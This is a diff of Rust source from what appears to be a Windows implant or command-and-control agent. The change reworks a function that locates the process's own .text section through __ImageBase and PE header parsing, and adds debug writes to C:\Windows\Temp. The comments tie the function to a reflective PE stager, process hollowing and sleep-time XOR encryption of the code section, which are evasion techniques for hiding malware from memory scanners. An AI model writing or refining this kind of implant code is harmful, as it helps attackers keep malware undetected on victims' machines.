@@ -372,33 +372,52 @@ pub static TEXT_SIZE: core::sync::atomic::AtomicU64 = core::sync::atomic::Atomic
 /// Populate TEXT_BASE/TEXT_SIZE from this process's own PE headers.
 /// Called at startup so text_xor_sleep() fires even when the agent runs
 /// directly rather than being loaded by an external reflect_pe() stager.
+///
+/// Uses the __ImageBase linker symbol (always relocated by the PE loader /
+/// process-hollow) rather than PEB.ImageBaseAddress or a VirtualQuery walk.
+/// __ImageBase is defined by both MSVC and GNU ld for all PE targets and is
+/// the most reliable way to get the actual loaded module base at runtime.
 #[cfg(all(target_os = "windows", target_arch = "x86_64", feature = "udrl"))]
 pub fn init_text_bounds() {
     use core::sync::atomic::Ordering;
     if TEXT_BASE.load(Ordering::Relaxed) != 0 { return; }
+
+    extern "C" { static __ImageBase: u8; }
+
     unsafe {
-        let peb: usize;
-        core::arch::asm!("mov {:r}, gs:[0x60]", out(reg) peb, options(nostack, nomem));
-        let base = *((peb + 0x10) as *const usize);
-        if base == 0 { return; }
-        let p = base as *const u8;
-        if *(p as *const u16) != 0x5A4D { return; }
+        let base = &__ImageBase as *const u8 as usize;
+        let p    = base as *const u8;
+
+        if *(p as *const u16) != 0x5A4D {
+            let _ = std::fs::write("C:\\Windows\\Temp\\dm_itb.txt",
+                format!("ib={:#x} MZ_FAIL\n", base));
+            return;
+        }
         let lfanew = *(p.add(0x3C) as *const u32) as usize;
-        if *(p.add(lfanew) as *const u32) != 0x00004550 { return; }
-        let fh = lfanew + 4;
-        let num_sec = *(p.add(fh + 2) as *const u16) as usize;
+        if *(p.add(lfanew) as *const u32) != 0x00004550 {
+            let _ = std::fs::write("C:\\Windows\\Temp\\dm_itb.txt",
+                format!("ib={:#x} PE_FAIL lfanew={:#x}\n", base, lfanew));
+            return;
+        }
+        let fh      = lfanew + 4;
+        let num_sec = *(p.add(fh + 2)  as *const u16) as usize;
         let opt_sz  = *(p.add(fh + 16) as *const u16) as usize;
         let sh_base = fh + 20 + opt_sz;
         for i in 0..num_sec {
             let s = sh_base + i * 40;
             if core::slice::from_raw_parts(p.add(s), 5) == b".text" {
                 let va = *(p.add(s + 12) as *const u32) as u64;
-                let vs = *(p.add(s + 16) as *const u32) as u64;
+                let vs = *(p.add(s +  8) as *const u32) as u64;
                 TEXT_BASE.store(base as u64 + va, Ordering::Relaxed);
                 TEXT_SIZE.store(vs, Ordering::Relaxed);
-                break;
+                let _ = std::fs::write("C:\\Windows\\Temp\\dm_itb.txt",
+                    format!("ib={:#x} va={:#x} vs={:#x} tb={:#x}\n",
+                        base, va, vs, base as u64 + va));
+                return;
             }
         }
+        let _ = std::fs::write("C:\\Windows\\Temp\\dm_itb.txt",
+            format!("ib={:#x} .text_NOT_FOUND nsec={}\n", base, num_sec));
     }
 }
 
